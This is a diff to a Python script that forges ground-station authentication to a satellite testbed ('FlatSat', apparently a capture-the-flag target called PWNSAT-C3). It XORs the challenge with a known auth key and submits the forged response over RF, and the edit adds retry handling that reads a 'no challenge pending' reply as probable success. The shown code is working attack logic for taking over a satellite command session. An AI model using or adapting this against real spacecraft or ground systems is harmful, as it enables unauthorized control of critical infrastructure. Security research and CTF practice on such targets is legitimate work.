@@ -167,8 +167,12 @@ def main() -> None:
               f"0x{challenge:08X} ^ 0x{args.auth_key:08X} = 0x{response:08X}")
 
         # --- Phase 0x01: submit the forged response ---
+        # Challenge is single-use. Over RF the uplink can be lost, so we retry on
+        # a missing reply; but 0x03 (NO CHALLENGE PENDING) means it was already
+        # consumed -- an earlier submit likely landed -- so 0x03 is not a rejection.
         session_confirmed = False
         explicit_rejection = False
+        consumed_unconfirmed = False
         for attempt in range(1, args.retries + 1):
             print(f"\n[*] Phase 0x01 -- submitting forged response (attempt {attempt}/{args.retries})...")
             raw_spp = build_command_packet("gs-auth", seq=args.seq + 10 + attempt,
@@ -181,15 +185,18 @@ def main() -> None:
             frames = rx.take_since(t0)
             reply = find_gs_access_reply(frames, verbose=not args.quiet)
             if reply is None:
-                print("    -> no GS_ACCESS reply yet, retrying...")
+                print("    -> no GS_ACCESS reply yet, retrying (RF uplink may have been lost)...")
                 continue
             if reply["auth_state"] == 0x01:
                 print(f"    -> ACCEPTED. Session active for {reply['session_remaining_s']}s "
                       f"-- forged, no real credentials ever used.")
                 session_confirmed = True
+            elif reply["auth_state"] == 0x03:
+                print("    -> auth_state=0x03 (NO CHALLENGE PENDING): challenge already consumed, "
+                      "an earlier submit most likely succeeded -- verify via gs-status.")
+                consumed_unconfirmed = True
             else:
-                print(f"    -> rejected: auth_state=0x{reply['auth_state']:02X} "
-                      f"(0x02=AUTH FAIL, 0x03=NO CHALLENGE PENDING)")
+                print(f"    -> rejected: auth_state=0x{reply['auth_state']:02X} (0x02=AUTH FAIL)")
                 explicit_rejection = True
             break
 
@@ -198,6 +205,10 @@ def main() -> None:
             print("[+] GS auth session forged successfully.")
         elif explicit_rejection:
             print("[!] FlatSat explicitly rejected the forged response -- see auth_state above.")
+        elif consumed_unconfirmed:
+            print("[~] Challenge consumed, ACK not captured -- the session was most likely forged. "
+                  "Confirm via GS_STATUS (PWNSAT-C3's 'gs-status') or the FlatSat console line "
+                  "'Ground station handshake accepted'.")
         else:
             # No reply captured doesn't mean rejected -- the RX can miss it
             # even when the FlatSat accepted. Confirm via GS_STATUS instead.
